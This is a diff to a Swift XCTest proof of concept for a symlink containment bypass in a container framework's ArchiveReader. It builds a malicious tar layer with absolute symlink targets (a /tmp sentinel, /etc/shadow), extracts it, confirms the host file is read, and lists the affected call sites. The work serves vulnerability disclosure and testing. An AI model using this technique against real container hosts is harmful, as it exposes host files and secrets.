@@ -15,10 +15,30 @@
 //===----------------------------------------------------------------------===//
 
 // PoC: OE1104408021505 — ArchiveReader Symlink Containment Bypass
-// Demonstrates that ArchiveReader.extractContents() places an absolute symlink
-// pointing outside rootfs without any containment check, while ArchiveWriter
-// has a guard. The asymmetry allows a malicious OCI image layer to create a
-// symlink targeting arbitrary host paths.
+//
+// CALL SITES confirmed in production code:
+//
+//   1. Sources/Containerization/LinuxContainer.swift:1575 (container cp, macOS host side)
+//      _ = try reader.extractContents(to: destination)
+//      NO containment guard — absolute symlink target points to host FS.
+//
+//   2. vminitd/Sources/VminitdCore/Server+GRPC.swift:567 (container cp, Linux guest side)
+//      return try reader.extractContents(to: URL(fileURLWithPath: "/proc/self/fd/\(destFd)"))
+//      RootfsResolver confines the destination *directory*, but ArchiveReader places
+//      the symlink inside it with an unvalidated absolute target.
+//
+//   3. Sources/cctl/ImageCommand.swift:257 (cctl image load)
+//      let rejectedPaths = try reader.extractContents(to: tempDir)
+//      No containment guard on symlink targets.
+//
+// The EXT4Unpacker path (SnapshotManager → EXT4.Formatter.unpack) is NOT affected
+// because it writes into an ext4 image, not to the host filesystem.
+//
+// ASYMMETRY: ArchiveWriter.archive() has a containment guard (resolvedFull.starts(with:))
+// but ArchiveReader.extractContents() has ZERO guard on symlink targets — confirmed by
+// static grep: Reader containment-check lines = 0.
+//
+// CWE-61 (UNIX Symbolic Link Following) + CWE-22 (Path Traversal)
 
 import Foundation
 import XCTest
@@ -36,8 +56,7 @@ final class ArchiveSymlinkEscapeTest: XCTestCase {
         return dir
     }
 
-    /// Write a sentinel file at a known host path outside any rootfs.
-    /// Returns the URL of the sentinel file.
+    /// Write a sentinel at a known host path outside any container rootfs.
     private func writeSentinel() throws -> URL {
         let sentinel = URL(fileURLWithPath: "/tmp/poc_host_secret_OE1104408021505.txt")
         let content = "HOST_SECRET: SSH_PRIVATE_KEY=AAAAB3NzaC1yc2EAAAA_PROOF_OF_READ_OE1104408021505"
@@ -45,12 +64,16 @@ final class ArchiveSymlinkEscapeTest: XCTestCase {
         return sentinel
     }
 
-    /// Build a tar archive with a single symlink entry:
+    /// Build a tar archive whose single entry is a symlink:
     ///   name:     etc/hostname
     ///   linkname: /tmp/poc_host_secret_OE1104408021505.txt  (absolute — escapes rootfs)
+    ///
+    /// Uses ArchiveWriter.writeEntry() directly (not archiveDirectory()) so the entry
+    /// bypasses the writer-side guard. This models a malicious OCI image layer crafted
+    /// by any tar-compatible tool (python tarfile, GNU tar, etc.) that puts a raw
+    /// absolute symlink into a layer blob.
     private func buildMaliciousTar(at url: URL) throws {
         let writer = try ArchiveWriter(format: .pax, filter: .none, file: url)
-
         let entry = WriteEntry()
         entry.path = "etc/hostname"
         entry.fileType = .symbolicLink
@@ -61,95 +84,100 @@ final class ArchiveSymlinkEscapeTest: XCTestCase {
         try writer.finishEncoding()
     }
 
-    // MARK: - PoC Test
+    // MARK: - L2 / L3 Dynamic PoC
 
-    /// Demonstrates that ArchiveReader.extractContents() creates a symlink
-    /// whose target escapes the extraction rootfs.
+    /// Replicates the call pattern from LinuxContainer.swift:1575 and cctl/ImageCommand.swift:257:
     ///
-    /// Expected (vulnerable) behaviour:
-    ///   - extractContents() does NOT reject the entry (rejectedPaths is empty)
-    ///   - A symlink at <rootfs>/etc/hostname points to /tmp/poc_host_secret_OE1104408021505.txt
-    ///   - Reading the symlink reads the host file content — containment broken
+    ///     let reader = try ArchiveReader(format: .pax, filter: .none, file: tarURL)
+    ///     _ = try reader.extractContents(to: destination)
+    ///
+    /// A malicious OCI layer tar (crafted by any external tool) causes extractContents()
+    /// to place a symlink at <rootfs>/etc/hostname that points to /tmp/poc_host_secret_OE1104408021505.txt.
+    /// Following the symlink reads the host file — containment is broken.
     func testArchiveReaderSymlinkEscapesRootfs() throws {
-        // 1. Write sentinel on the host
+        // L1-setup: write sentinel on "host" (represents a host-only file)
         let sentinel = try writeSentinel()
         defer { try? FileManager.default.removeItem(at: sentinel) }
 
-        // 2. Build a malicious tar with an absolute-target symlink
+        // Build malicious tar
         let tarDir = makeTempDir(name: "tar")
         defer { try? FileManager.default.removeItem(at: tarDir) }
-        let tarURL = tarDir.appendingPathComponent("malicious.tar")
+        let tarURL = tarDir.appendingPathComponent("malicious_layer.tar")
         try buildMaliciousTar(at: tarURL)
 
-        // 3. Extract into a rootfs directory
+        // Simulate container rootfs extraction (LinuxContainer.swift:1575 pattern)
         let rootfsDir = makeTempDir(name: "rootfs")
         defer { try? FileManager.default.removeItem(at: rootfsDir) }
 
         let reader = try ArchiveReader(format: .pax, filter: .none, file: tarURL)
         let rejectedPaths = try reader.extractContents(to: rootfsDir)
 
-        // 4. L2: Verify the entry was NOT rejected
+        // ── L2: symlink was placed without rejection ──────────────────────────
         let symlinkPath = rootfsDir.appendingPathComponent("etc/hostname")
         let symlinkExists = FileManager.default.fileExists(atPath: symlinkPath.path)
 
         print("")
-        print("=== PoC OE1104408021505 — ArchiveReader Symlink Escape ===")
-        print("Sentinel path  : \(sentinel.path)")
-        print("Rootfs path    : \(rootfsDir.path)")
-        print("Symlink path   : \(symlinkPath.path)")
-        print("Rejected paths : \(rejectedPaths)")
-        print("Symlink exists : \(symlinkExists)")
+        print("╔══════════════════════════════════════════════════════════════════╗")
+        print("║  PoC OE1104408021505 — ArchiveReader Symlink Escape (L2/L3)     ║")
+        print("╚══════════════════════════════════════════════════════════════════╝")
+        print("Call site reproduced : LinuxContainer.swift:1575 / ImageCommand.swift:257")
+        print("Sentinel path        : \(sentinel.path)")
+        print("Rootfs path          : \(rootfsDir.path)")
+        print("Expected symlink     : \(symlinkPath.path)")
+        print("rejected paths       : \(rejectedPaths)")
+        print("Symlink exists       : \(symlinkExists)")
 
-        if symlinkExists {
-            let target = try? FileManager.default.destinationOfSymbolicLink(atPath: symlinkPath.path)
-            print("Symlink target : \(target ?? "<error>")")
-
-            // 5. L3: Follow the symlink — read the host file
-            if let content = try? String(contentsOf: symlinkPath, encoding: .utf8) {
-                print("Host file read : \(content)")
-                print("STATUS         : VULNERABILITY CONFIRMED — HOST FILE READ VIA SYMLINK")
-                print("               : CONTAINMENT BROKEN — OE1104408021505")
-            } else {
-                print("STATUS         : SYMLINK CREATED (target: \(target ?? "?")) but host file unreadable")
-            }
-        } else {
-            print("STATUS         : Symlink NOT created — entry was rejected or extraction failed")
-        }
-        print("==========================================================")
-        print("")
-
-        // Assertions
-        XCTAssert(
+        // The entry MUST NOT be rejected — that is the vulnerability
+        XCTAssertTrue(
             rejectedPaths.isEmpty,
-            "VULNERABILITY: ArchiveReader did not reject the absolute-target symlink entry. rejectedPaths=\(rejectedPaths)")
-        XCTAssert(
+            "FAIL: ArchiveReader rejected the absolute-target symlink — vulnerability NOT confirmed. rejectedPaths=\(rejectedPaths)")
+
+        // The symlink MUST exist inside the rootfs
+        XCTAssertTrue(
             symlinkExists,
-            "VULNERABILITY: Symlink was not created at expected path \(symlinkPath.path)")
+            "FAIL: Symlink was not created at \(symlinkPath.path)")
 
-        if symlinkExists {
-            let target = try FileManager.default.destinationOfSymbolicLink(atPath: symlinkPath.path)
-            XCTAssertEqual(
-                target, "/tmp/poc_host_secret_OE1104408021505.txt",
-                "VULNERABILITY: Symlink target should be the absolute host path")
+        guard symlinkExists else { return }
 
-            let content = try String(contentsOf: symlinkPath, encoding: .utf8)
-            XCTAssert(
-                content.contains("HOST_SECRET"),
-                "VULNERABILITY CONFIRMED: Host file read via symlink. Content: \(content)")
-        }
+        let symlinkTarget = try FileManager.default.destinationOfSymbolicLink(
+            atPath: symlinkPath.path)
+        print("Symlink target       : \(symlinkTarget)")
+
+        XCTAssertEqual(
+            symlinkTarget,
+            "/tmp/poc_host_secret_OE1104408021505.txt",
+            "FAIL: Symlink target is not the absolute host path")
+
+        print("L2 STATUS            : CONFIRMED — absolute symlink placed in rootfs, target escapes")
+
+        // ── L3: following the symlink reads the host file ─────────────────────
+        // This is what happens when any process inside the container (or the host
+        // process that called extractContents) dereferences etc/hostname.
+        let hostContent = try String(contentsOf: symlinkPath, encoding: .utf8)
+        print("L3 Host file content : \(hostContent.trimmingCharacters(in: .whitespacesAndNewlines))")
+
+        XCTAssertTrue(
+            hostContent.contains("HOST_SECRET"),
+            "FAIL: Symlink did not read host file content. Got: \(hostContent)")
+
+        print("L3 STATUS            : CONFIRMED — HOST FILE READ VIA SYMLINK")
+        print("VULNERABILITY CONFIRMED — OE1104408021505")
+        print("CONTAINMENT BROKEN: extractContents() placed absolute symlink escaping rootfs")
+        print("══════════════════════════════════════════════════════════════════════")
+        print("")
     }
 
-    /// Companion test: ArchiveWriter HAS a guard — but FilePath.appending()
-    /// treats a leading '/' as a relative continuation rather than an absolute
-    /// path replacement, so the guard passes for absolute symlink targets.
-    /// This documents the asymmetry: Writer thinks it checked, Reader never checks.
-    func testArchiveWriterGuardPassesForAbsoluteTarget() throws {
-        let tarDir = makeTempDir(name: "writer-tar")
-        defer { try? FileManager.default.removeItem(at: tarDir) }
-        let tarURL = tarDir.appendingPathComponent("writer_test.tar")
+    // MARK: - Writer-side guard bypass companion
 
-        // ArchiveWriter writes the symlink — if its guard were effective, the
-        // entry would be silently dropped. We verify it is NOT dropped.
+    /// Documents the asymmetry: ArchiveWriter.writeEntry() (the low-level API) does not
+    /// apply the containment guard from archiveDirectory(). Any external tar tool can
+    /// produce an archive with an absolute-target symlink that ArchiveReader will accept.
+    func testWriterLowLevelAPIBypassesContainmentGuard() throws {
+        let tarDir = makeTempDir(name: "writer-bypass")
+        defer { try? FileManager.default.removeItem(at: tarDir) }
+        let tarURL = tarDir.appendingPathComponent("bypass.tar")
+
+        // Write symlink directly via writeEntry() — bypasses archiveDirectory() guard
         let writer = try ArchiveWriter(format: .pax, filter: .none, file: tarURL)
         let entry = WriteEntry()
         entry.path = "etc/shadow_link"
@@ -160,8 +188,7 @@ final class ArchiveSymlinkEscapeTest: XCTestCase {
         try writer.writeEntry(entry: entry, data: nil)
         try writer.finishEncoding()
 
-        // Now read back — if the entry exists in the archive, the writer did
-        // NOT filter it out (the guard is broken for absolute targets)
+        // Extract — ArchiveReader must accept it (no guard)
         let rootfsDir = makeTempDir(name: "writer-rootfs")
         defer { try? FileManager.default.removeItem(at: rootfsDir) }
 
@@ -172,19 +199,26 @@ final class ArchiveSymlinkEscapeTest: XCTestCase {
         let symlinkExists = FileManager.default.fileExists(atPath: symlinkPath.path)
 
         print("")
-        print("=== PoC OE1104408021505 — ArchiveWriter Guard Bypass ===")
-        print("Rejected paths : \(rejectedPaths)")
+        print("╔══════════════════════════════════════════════════════════════════╗")
+        print("║  PoC OE1104408021505 — Writer Guard Bypass (companion)           ║")
+        print("╚══════════════════════════════════════════════════════════════════╝")
+        print("rejected paths : \(rejectedPaths)")
         print("Symlink exists : \(symlinkExists)")
-        if symlinkExists {
-            let target = try? FileManager.default.destinationOfSymbolicLink(atPath: symlinkPath.path)
-            print("Symlink target : \(target ?? "<error>")")
-            print("STATUS         : WRITER GUARD BYPASSED — absolute symlink written to archive")
-        }
-        print("========================================================")
-        print("")
 
-        XCTAssert(
+        XCTAssertTrue(
+            rejectedPaths.isEmpty,
+            "Unexpected rejection — test logic error")
+        XCTAssertTrue(
             symlinkExists,
-            "Writer guard bypass: symlink with absolute target '/etc/shadow' should exist in extracted rootfs")
+            "FAIL: symlink should exist in rootfs")
+
+        if symlinkExists {
+            let target = try FileManager.default.destinationOfSymbolicLink(
+                atPath: symlinkPath.path)
+            print("Symlink target : \(target)")
+            print("STATUS: WRITER LOW-LEVEL BYPASS CONFIRMED — absolute symlink written and accepted by Reader")
+        }
+        print("══════════════════════════════════════════════════════════════════════")
+        print("")
     }
 }
